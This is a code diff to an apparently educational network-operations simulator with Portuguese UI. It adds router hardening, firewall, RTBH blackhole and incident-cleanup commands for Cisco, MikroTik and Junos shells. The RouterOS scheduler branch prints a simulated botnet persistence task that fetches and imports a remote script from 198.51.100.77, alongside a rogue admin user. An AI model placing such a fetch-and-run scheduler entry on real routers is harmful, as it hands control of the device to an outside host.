@@ -77,7 +77,7 @@
       if (holdsLan) {
         for (const p of ipam.prefixes.filter((x) => x.role === 'tenant' || (x.role === 'public' && x.source !== 'isp'))) {
           const pp = dcim().parsePrefix(p.prefix);
-          out.push({ net: p.prefix, ip: dcim().n2ip(dcim().ip2n(pp.base) + 1), len: pp.len, vid: p.vlan || 30, role: p.role, name: p.vlan ? 'vlan' + p.vlan : 'public' });
+          out.push({ net: p.prefix, ip: dcim().n2ip(pp.net + 1), len: pp.len, vid: p.vlan || 30, role: p.role, name: p.vlan ? 'vlan' + p.vlan : 'public' });
         }
       }
       if (state.isp.term && state.isp.term.dev === dev.id) out.push({ net: '192.0.2.0/30', ip: '192.0.2.2', len: 30, wan: 'primary', iface: state.isp.term.iface, nh: '192.0.2.1', as: 64500 });
@@ -459,7 +459,7 @@
 
   function ciscoShell(nx) {
     const EXEC = ['show', 'configure', 'ping', 'traceroute', 'write', 'copy', 'terminal', 'exit', 'quit', 'logout', 'clear', 'reload', 'help'];
-    const CONF = ['interface', 'hostname', 'end', 'exit', 'do', 'errdisable', 'no', 'spanning-tree', 'vlan'];
+    const CONF = ['interface', 'hostname', 'end', 'exit', 'do', 'errdisable', 'no', 'spanning-tree', 'vlan', 'ip'];
     const IF = ['shutdown', 'no', 'description', 'switchport', 'speed', 'duplex', 'spanning-tree', 'exit', 'end', 'do', 'interface'];
     const sh = {
       prompt(env) { return env.dev.name + ciscoPromptSuffix(env.ctx); },
@@ -478,6 +478,7 @@
           '  show logging · show ip route' + (cat(env.dev) === 'router' ? ' · show ip bgp summary' : ''),
           '  configure terminal → interface <porta> → shutdown / no shutdown → end → write memory',
           '  Porta em err-disable: entre na interface e faça "shutdown" seguido de "no shutdown".',
+          '  Segurança (config): no ip http server · no ip http secure-server · ip route <IP> 255.255.255.255 Null0 (RTBH)',
           '  Pipes: | include X · | exclude X · | begin X · | count',
         ]);
       },
@@ -546,6 +547,8 @@
           return;
         }
         if (ctx.mode === 'config') {
+          const r = ciscoSecurity(env, argv);
+          if (r !== undefined) return r;
           const w = kw(lw, CONF);
           if (w === 'hostname') return env.dim('(o hostname é gerenciado pelo DCIM: renomeie o equipamento lá)');
           if (w === 'errdisable' || w === 'spanning-tree' || w === 'vlan' || w === 'no') return; // aceitos, sem efeito no simulador
@@ -602,11 +605,42 @@
   T.shells.iosxe = ciscoShell(false);
   T.shells.nxos = ciscoShell(true);
 
+  /**
+   * Segurança no IOS XE (modo config): ip route <ip> 255.255.255.255 Null0 (RTBH)
+   * e no ip http server / no ip http secure-server (fecha a interface web).
+   */
+  function ciscoSecurity(env, argv) {
+    const { state, dev } = env;
+    const SEC = DCT.sim.security;
+    const neg = kw(argv[0], ['no']) === 'no';
+    const a = (neg ? argv.slice(1) : argv).map((x) => x.toLowerCase());
+    if (kw(a[0], ['ip']) !== 'ip') return undefined;
+    const sub = kw(a[1], ['route', 'http']);
+    if (sub === 'http') {
+      const which = kw(a[2], ['server', 'secure-server', 'authentication', 'access-class']);
+      if (which !== 'server' && which !== 'secure-server') return null;
+      const c = SEC.cisco(state, dev);
+      c[which === 'server' ? 'http' : 'https'] = !neg;
+      SEC.recheck(state, dev);
+      return null;
+    }
+    if (sub === 'route') {
+      const [ip, mask, nh] = (neg ? argv.slice(1) : argv).slice(2);
+      if (!ip || !mask) return env.err('% Incomplete command.');
+      if (mask !== '255.255.255.255' || !/^null0$/i.test(nh || '')) return env.dim('(simulador: só rotas /32 para Null0 são usadas, para blackhole/RTBH)');
+      if (!SEC.edges(state).some((d) => d.id === dev.id)) return env.err('% Este roteador não fala BGP com a operadora: o blackhole precisa sair do roteador de borda.');
+      const res = neg ? SEC.removeBlackhole(state, ip) : SEC.addBlackhole(state, ip, 'router');
+      if (!res.ok) return env.err('% ' + res.msg);
+      return neg ? null : env.dim('(redistribuída no BGP com a community 65535:666: a operadora descarta o tráfego para ' + ip + ')');
+    }
+    return undefined;
+  }
+
   // =====================================================================
   //  MikroTik RouterOS 7
   // =====================================================================
-  const ROS_MENUS = ['interface', 'interface ethernet', 'interface bridge', 'ip', 'ip address', 'ip route', 'ip neighbor', 'ip arp', 'system', 'system resource', 'system health', 'system identity', 'system routerboard', 'system clock', 'log', 'routing', 'routing bgp', 'routing bgp session', 'tool'];
-  const ROS_TOP = ['interface', 'ip', 'system', 'log', 'routing', 'ping', 'export', 'tool', 'quit'];
+  const ROS_MENUS = ['interface', 'interface ethernet', 'interface bridge', 'ip', 'ip address', 'ip route', 'ip neighbor', 'ip arp', 'ip service', 'ip firewall', 'ip firewall filter', 'system', 'system resource', 'system health', 'system identity', 'system routerboard', 'system clock', 'system scheduler', 'log', 'routing', 'routing bgp', 'routing bgp session', 'tool', 'user'];
+  const ROS_TOP = ['interface', 'ip', 'system', 'log', 'routing', 'ping', 'export', 'tool', 'user', 'quit'];
   const rosBoard = { sw_crs326: { name: 'CRS326-24G-2S+', cpu: 'ARMv7', cpus: 1, mhz: 800, mem: 512, arch: 'arm' }, rt_ccr2004: { name: 'CCR2004-16G-2S+', cpu: 'ARM64', cpus: 4, mhz: 1700, mem: 4096, arch: 'arm64' }, rt_ccr2116: { name: 'CCR2116-12G-4S+', cpu: 'ARM64', cpus: 16, mhz: 2000, mem: 16384, arch: 'arm64' } };
   function rosResolveMenu(ctx, words) {
     let path = words[0] && words[0].startsWith('/') ? [] : (ctx.menu ? ctx.menu.split(' ') : []);
@@ -614,7 +648,8 @@
     const toks = [];
     for (const w of words) {
       if (w === '/') { path = []; continue; }
-      for (const part of w.split('/').filter((x, i) => x || i > 0)) toks.push(part);
+      // Argumentos chave=valor (dst-address=203.0.113.5/32) não são caminhos de menu.
+      for (const part of (w.includes('=') ? [w] : w.split('/').filter((x, i) => x || i > 0))) toks.push(part);
       if (w.startsWith('/') && !toks.length) path = [];
     }
     let i = 0;
@@ -743,6 +778,7 @@
         if (n.wan && T.portStatus(state, dev, n.iface).st !== 'connected') continue;
         rows.push(['DAc ', n.net, n.wan ? n.iface : n.vid ? 'vlan' + n.vid : 'bridge', '0']);
       }
+      if (DCT.sim.security.edges(state).some((d) => d.id === dev.id)) for (const bh of state.security.blackholes.filter((x) => x.by === 'router')) rows.push(['Asb ', bh.ip + '/32', 'blackhole', '1']);
       return table(['    ', 'DST-ADDRESS', 'GATEWAY', 'DISTANCE'], rows, null, 1).forEach((l, k) => env.out(l, k && /^ s/.test(l) ? 'warn' : null));
     }
     if ((menu === 'ip neighbor') && isPrint) {
@@ -799,9 +835,145 @@
         env.out(' ' + i + ' ' + (up ? 'E' : ' ') + ' remote.address=' + w.nh + ' .as=' + w.as + ' local.address=' + w.ip + ' .as=64512 prefix-count=' + (up ? 1 : 0) + ' uptime=' + (up ? rosUptime(state, dev, 0) : ''), up ? null : 'err');
       });
     }
+    const sec = rosSecurity(env, menu, cmd, args, isPrint);
+    if (sec !== undefined) return sec;
     if (cmd === '?' || cmd === 'help') return env.out('print  ' + (menu.startsWith('interface') ? 'enable  disable  set  monitor' : ''));
     return env.err('bad command name ' + cmd + ' (line 1 column ' + (Math.max(1, line.indexOf(rest[0]) + 1)) + ')');
   }
+  /**
+   * Segurança no RouterOS: serviços de gerência, firewall de input, rotas
+   * blackhole (RTBH), agendador e usuários (limpeza de invasão) e torch.
+   * Retorna undefined quando o comando não é deste grupo.
+   */
+  function rosSecurity(env, menu, cmd, args, isPrint) {
+    const { state, dev } = env;
+    const SEC = DCT.sim.security;
+    const r = SEC.ros(state, dev);
+    const isEdge = SEC.edges(state).some((d) => d.id === dev.id);
+    const joined = args.join(' ');
+    const val = (k) => { const m = new RegExp('(?:^|[\\s\\[])' + k + '=("[^"]*"|[^\\s\\]]+)').exec(joined); return m ? m[1].replace(/"/g, '') : null; };
+    const botnet = state.incidents.find((i) => i.kind === 'router_botnet' && i.targetId === dev.id && i.status === 'open');
+    const wan = l3(state, dev).find((n) => n.wan);
+    if (menu === 'ip service') {
+      if (isPrint) {
+        env.lines(['Flags: X - DISABLED, I - INVALID', 'Columns: NAME, PORT, ADDRESS, CERTIFICATE, VRF, MAX-SESSIONS']);
+        const rows = SEC.ROS_SERVICES.map((s, i) => [String(i), r.disabled.includes(s.name) ? 'X' : ' ', s.name, String(s.port), r.restricted[s.name] || '', '', 'main', '20']);
+        return table(['#', ' ', 'NAME', 'PORT', 'ADDRESS', 'CERTIFICATE', 'VRF', 'MAX-SESSIONS'], rows, null, 1).forEach((l, k) => env.out(l, k && / X /.test(l.slice(0, 4)) ? 'dim' : null));
+      }
+      const pick = (txt) => {
+        const names = String(txt || '').replace(/^numbers=/, '').split(',').filter(Boolean);
+        const out = [];
+        for (const n of names) {
+          const s = /^\d+$/.test(n) ? SEC.ROS_SERVICES[+n] : SEC.ROS_SERVICES.find((x) => x.name === n);
+          if (!s) { env.err('no such item'); return null; }
+          out.push(s.name);
+        }
+        return out;
+      };
+      if (kw(cmd, ['disable']) === 'disable' || kw(cmd, ['enable']) === 'enable') {
+        const list = pick(args[0]);
+        if (!list) return null;
+        const on = kw(cmd, ['enable']) === 'enable';
+        r.disabled = on ? r.disabled.filter((n) => !list.includes(n)) : [...new Set(r.disabled.concat(list))];
+        SEC.recheck(state, dev);
+        return null;
+      }
+      if (kw(cmd, ['set']) === 'set') {
+        const list = pick(args[0]);
+        if (!list) return null;
+        const addr = val('address'), dis = val('disabled');
+        for (const n of list) {
+          if (addr != null) { if (addr) r.restricted[n] = addr; else delete r.restricted[n]; }
+          if (dis != null) r.disabled = /^(yes|true)$/.test(dis) ? [...new Set(r.disabled.concat(n))] : r.disabled.filter((x) => x !== n);
+        }
+        SEC.recheck(state, dev);
+        return null;
+      }
+    }
+    if (menu === 'ip firewall filter') {
+      if (isPrint) {
+        env.out('Flags: X - DISABLED, I - INVALID; D - DYNAMIC');
+        if (!r.fwDropWan) return null;
+        return env.lines([' 0    ;;; bloqueia a gerência pela internet', '      chain=input action=drop in-interface=' + (wan ? wan.iface : 'sfp-sfpplus1') + ' log=no log-prefix=""']);
+      }
+      if (kw(cmd, ['add']) === 'add') {
+        const chain = val('chain'), action = val('action'), inIf = val('in-interface');
+        if (!chain || !action) return env.err('failure: chain and action required');
+        if (chain === 'input' && /^(drop|reject)$/.test(action) && wan && inIf === wan.iface) { r.fwDropWan = true; SEC.recheck(state, dev); }
+        else if (chain === 'input' && /^(drop|reject)$/.test(action) && !inIf) return env.err('(recusado pelo NOC: input drop sem in-interface derrubaria a sua própria sessão de gerência)');
+        else env.dim('(regra criada; sem efeito na gerência exposta: use chain=input action=drop in-interface=' + (wan ? wan.iface : '<porta WAN>') + ')');
+        return null;
+      }
+      if (kw(cmd, ['remove']) === 'remove') { if (r.fwDropWan) { r.fwDropWan = false; SEC.recheck(state, dev); } return null; }
+    }
+    if (menu === 'ip route' && (kw(cmd, ['add']) === 'add' || kw(cmd, ['remove']) === 'remove')) {
+      const dst = val('dst-address');
+      const ip = dst ? dst.replace(/\/32$/, '') : null;
+      if (kw(cmd, ['add']) === 'add') {
+        if (!dst) return env.err('failure: dst-address required');
+        if (!/\/32$/.test(dst)) return env.err('(simulador: só rotas blackhole /32 para RTBH são aceitas aqui)');
+        if (!/\bblackhole\b/.test(joined) && val('type') !== 'blackhole') return env.err('(use: /ip route add dst-address=' + dst + ' blackhole)');
+        if (!isEdge) return env.err('(este roteador não fala BGP com a operadora; o blackhole precisa sair do roteador de borda)');
+        const res = SEC.addBlackhole(state, ip, 'router');
+        if (!res.ok) return env.err('failure: ' + res.msg);
+        return env.dim('(rota anunciada à operadora com a community 65535:666; o tráfego para ' + ip + ' passa a ser descartado lá)');
+      }
+      const target = ip || (state.security.blackholes[+args[0]] || {}).ip;
+      if (!target) return env.err('no such item');
+      const res = SEC.removeBlackhole(state, target);
+      if (!res.ok) return env.err('no such item');
+      return null;
+    }
+    if (menu === 'system scheduler') {
+      if (isPrint) {
+        env.out('Flags: X - DISABLED');
+        if (botnet && !r.sched) env.lines([' 0   name="upd" start-time=startup interval=5m owner="system1" policy=ftp,reboot,read,write,policy,test,password,sniff,sensitive', '      on-event=/tool fetch url="http://198.51.100.77/u.rsc" dst-path=u.rsc; /import u.rsc'], 'err');
+        return null;
+      }
+      if (kw(cmd, ['remove']) === 'remove') {
+        if (!botnet || r.sched) return env.err('no such item');
+        r.sched = true;
+        SEC.tryCleanRouter(state, dev);
+        return null;
+      }
+    }
+    if (menu === 'user') {
+      if (isPrint) {
+        env.out('Columns: NAME, GROUP, LAST-LOGGED-IN');
+        const rows = [['0', 'admin', 'full', 'hoje']];
+        if (botnet && !r.user) rows.push(['1', 'system1', 'full', 'hoje (' + (wan ? '203.0.113.' + (40 + hash(dev.id) % 150) : '?') + ')']);
+        return table(['#', 'NAME', 'GROUP', 'LAST-LOGGED-IN'], rows, null, 1).forEach((l, k) => env.out(l, /system1/.test(l) ? 'err' : k === 0 ? null : null));
+      }
+      if (kw(cmd, ['remove']) === 'remove') {
+        const who = (args[0] || '').replace(/^numbers=/, '');
+        if (who === 'admin' || who === '0') return env.err('failure: can not remove yourself');
+        if (!botnet || r.user || (who !== 'system1' && who !== '1')) return env.err('no such item');
+        r.user = true;
+        SEC.tryCleanRouter(state, dev);
+        return null;
+      }
+    }
+    if (menu === 'tool' && kw(cmd, ['torch']) === 'torch') {
+      const ifc = val('interface') || args[0];
+      if (!ifc) return env.err('failure: interface required');
+      const rows = [];
+      for (const a of SEC.attacks(state)) {
+        const m = SEC.mitigation(state, a);
+        const V = DCT.data.security.vectors[a.vector];
+        if (m.residualGbps <= 0) continue;
+        rows.push([V.proto === 'UDP' ? '17 (udp)' : '6 (tcp)', String(V.sport || (1024 + hash(a.id) % 60000)), a.ip, String(V.dport || 0), fmtBps(m.residualGbps * 1e9), lpad(Math.round(a.pps * m.residualGbps / a.gbps), 9)]);
+      }
+      for (const c of state.contracts.slice(0, 5)) {
+        const ip = SEC.contractIp(state, c);
+        if (ip) rows.push(['6 (tcp)', '443', ip, String(40000 + hash(c.id) % 20000), fmtBps(c.req.mbps * 1e6 * 0.4), lpad(Math.round(c.req.mbps * 40), 9)]);
+      }
+      env.out('Columns: PROTOCOL, SRC-PORT, DST-ADDRESS, DST-PORT, RX, RX-PACKETS (interface=' + ifc + ')');
+      return env.lines(table(['PROTOCOL', 'SRC-PORT', 'DST-ADDRESS', 'DST-PORT', 'RX', 'RX-PACKETS'], rows, null, 1));
+    }
+    return undefined;
+  }
+  const fmtBps = (bps) => (bps >= 1e9 ? (bps / 1e9).toFixed(1) + 'Gbps' : bps >= 1e6 ? (bps / 1e6).toFixed(1) + 'Mbps' : Math.round(bps / 1e3) + 'kbps');
+
   T.shells.routeros = {
     prompt(env) { return '[admin@' + env.dev.name + '] ' + (env.ctx.menu ? '/' + env.ctx.menu.replace(/ /g, '/') : '') + '> '; },
     banner(env) {
@@ -809,7 +981,7 @@
     },
     help(env) {
       env.hl('MikroTik RouterOS 7 — ' + EQ[env.dev.model].name + '. Menus com "/", ".." volta um nível.');
-      env.lines(['  /interface print · /interface disable ether5 · /interface enable ether5', '  /interface ethernet monitor ether5 · /ip address print · /ip route print', '  /ip neighbor print · /system resource print · /system health print', '  /log print · /ping 10.0.0.1 · /export · quit', '  Porta desativada por loop-protect: /interface disable <porta> e depois /interface enable <porta>.']);
+      env.lines(['  /interface print · /interface disable ether5 · /interface enable ether5', '  /interface ethernet monitor ether5 · /ip address print · /ip route print', '  /ip neighbor print · /system resource print · /system health print', '  /log print · /ping 10.0.0.1 · /export · quit', '  Porta desativada por loop-protect: /interface disable <porta> e depois /interface enable <porta>.', '  Segurança: /ip service print · /ip service disable telnet,ftp,www,api,api-ssl,winbox', '    /ip firewall filter add chain=input in-interface=<WAN> action=drop · /tool torch interface=<WAN>', '    /ip route add dst-address=<IP>/32 blackhole (RTBH) · /ip route remove [find dst-address=<IP>/32]', '    /system scheduler print · /user print']);
     },
     exec(env, argv, line) {
       if (line.trim() === '/' ) { env.ctx.menu = ''; return; }
@@ -821,7 +993,7 @@
       return rosExec(env, menu, rest, line);
     },
     complete(env, parts) {
-      const words = ['/interface', '/ip', '/system', '/log', '/ping', '/export', 'print', 'enable', 'disable', 'monitor', 'address', 'route', 'neighbor', 'resource', 'health', 'identity', 'routerboard', 'ethernet', 'quit'];
+      const words = ['/interface', '/ip', '/system', '/log', '/ping', '/export', '/user', '/tool', 'print', 'enable', 'disable', 'monitor', 'address', 'route', 'neighbor', 'resource', 'health', 'identity', 'routerboard', 'ethernet', 'service', 'firewall', 'filter', 'scheduler', 'torch', 'blackhole', 'remove', 'add', 'quit'];
       if (parts.length >= 2 && /^(enable|disable|monitor)$/.test(parts[parts.length - 2])) return ifaces(env.dev).map((i) => i.name);
       return words;
     },
@@ -1007,6 +1179,12 @@
         if (p[2] === 'description' || p[2] === 'unit' || p[2] === 'mtu') return edit();
         return env.err('syntax error.');
       }
+      // Segurança: aplicados no commit (RTBH por rota discard; J-Web e telnet fechados).
+      const pj = p.join(' ');
+      const rt = /^routing-options static route (\d+\.\d+\.\d+\.\d+)\/32( discard)?/.exec(pj);
+      if (rt && (w === 'delete' || rt[2])) { ctx.sec = (ctx.sec || []).concat({ op: w === 'set' ? 'bh+' : 'bh-', ip: rt[1] }); return edit(); }
+      const sv = /^system services (web-management|telnet)/.exec(pj);
+      if (sv) { ctx.sec = (ctx.sec || []).concat({ op: w === 'set' ? 'svc+' : 'svc-', svc: sv[1] }); return edit(); }
       if (kw(p[0], ['system', 'protocols', 'routing-options', 'policy-options', 'firewall', 'vlans']) ) { env.dim('(aceito, mas sem efeito no simulador)'); return edit(); }
       return env.err('syntax error.');
     }
@@ -1015,11 +1193,24 @@
       if (argv[1] && kw(argv[1], ['check']) === 'check') { env.ok('configuration check succeeds'); return edit(); }
       for (const n of ch) dcim().setAdmin(state, dev.id, n, !ctx.cand[n]);
       ctx.cand = {};
+      for (const op of ctx.sec || []) {
+        const SEC = DCT.sim.security;
+        if (op.op === 'bh+' || op.op === 'bh-') {
+          if (!SEC.edges(state).some((d) => d.id === dev.id)) { env.err('warning: este roteador não fala BGP com a operadora; a rota discard não sai como blackhole'); continue; }
+          const r = op.op === 'bh+' ? SEC.addBlackhole(state, op.ip, 'router') : SEC.removeBlackhole(state, op.ip);
+          if (!r.ok) env.err('warning: ' + r.msg);
+        } else {
+          const j = SEC.junos(state, dev);
+          j[op.svc === 'telnet' ? 'telnet' : 'web'] = op.op === 'svc+';
+          SEC.recheck(state, dev);
+        }
+      }
+      ctx.sec = [];
       env.ok('commit complete');
       if (argv[1] && kw(argv[1], ['and-quit']) === 'and-quit') { ctx.mode = 'exec'; env.out('Exiting configuration mode'); return; }
       return edit();
     }
-    if (w === 'rollback') { ctx.cand = {}; env.out('load complete'); return edit(); }
+    if (w === 'rollback') { ctx.cand = {}; ctx.sec = []; env.out('load complete'); return edit(); }
     if (w === 'exit' || w === 'quit') {
       const ch = Object.keys(ctx.cand).filter((n) => ctx.cand[n] !== (dcim().ifaceState(state, dev.id, n) === 'admin-down'));
       if (ch.length) {
@@ -1045,7 +1236,7 @@
     banner(env) { env.lines(['--- JUNOS 23.4R2-S2.1 Kernel 64-bit  JNPR-12.1-20240805.1d6fbc2_buil', ''], 'dim'); },
     help(env) {
       env.hl('Juniper Junos — MX204. Configuração em duas etapas: altere e depois "commit".');
-      env.lines(['  show interfaces terse · show interfaces <porta> · show chassis hardware | environment | alarms', '  show lldp neighbors · show route · show bgp summary · show log messages · show system uptime', '  configure → set interfaces <porta> disable / delete interfaces <porta> disable → show | compare → commit → exit', '  rollback 0 descarta alterações não commitadas · "run <cmd>" executa comandos operacionais no modo configure', '  Pipes: | match X · | except X · | count · | last N · | no-more']);
+      env.lines(['  show interfaces terse · show interfaces <porta> · show chassis hardware | environment | alarms', '  show lldp neighbors · show route · show bgp summary · show log messages · show system uptime', '  configure → set interfaces <porta> disable / delete interfaces <porta> disable → show | compare → commit → exit', '  rollback 0 descarta alterações não commitadas · "run <cmd>" executa comandos operacionais no modo configure', '  Segurança: delete system services web-management · delete system services telnet · set routing-options static route <IP>/32 discard (RTBH)', '  Pipes: | match X · | except X · | count · | last N · | no-more']);
     },
     exec(env, argv, line) {
       if (env.ctx.mode === 'config') return junosConf(env, argv, line);
